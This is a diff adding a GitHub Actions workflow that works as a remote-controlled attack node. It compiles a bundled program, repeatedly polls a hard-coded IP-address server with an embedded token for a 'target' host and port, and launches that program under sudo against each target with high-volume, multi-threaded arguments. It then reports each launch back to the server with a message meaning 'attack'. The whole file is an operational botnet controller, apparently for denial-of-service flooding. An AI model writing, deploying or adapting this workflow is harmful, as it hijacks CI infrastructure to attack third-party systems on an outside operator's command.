@@ -1,0 +1,33 @@
+name: center
+on:
+  workflow_dispatch:
+    inputs:
+      n: {description: "threads", required: false, default: "4"}
+jobs:
+  ctl:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    steps:
+      - uses: actions/checkout@v4
+      - name: control
+        env:
+          N: ${{ inputs.n }}
+          BASE: http://3.25.200.49:8080
+          TOK: k0ch-1nternal-9f2a
+        run: |
+          gcc -O2 -pthread -w -o ck ck.c
+          CUR=""
+          for i in $(seq 1 12000); do
+            R=$(curl -s -m 4 "$BASE/task?t=$TOK")
+            T=$(printf '%s' "$R" | sed -n 's/.*"target":"\([^"]*\)".*/\1/p')
+            if [ "$T" != "$CUR" ]; then
+              sudo pkill -x ck 2>/dev/null
+              CUR="$T"
+              if [ -n "$T" ]; then
+                H=${T%%:*}; P=${T##*:}
+                sudo nohup ./ck "$H" "$P" 900 "$N" - - vol 64 >/dev/null 2>&1 &
+                curl -s -m 4 "$BASE/ghlog?t=$TOK&m=%D0%B0%D0%B0%D1%82%D0%B0%D0%BA%D0%B0%20$T" >/dev/null
+              fi
+            fi
+            sleep 1
+          done
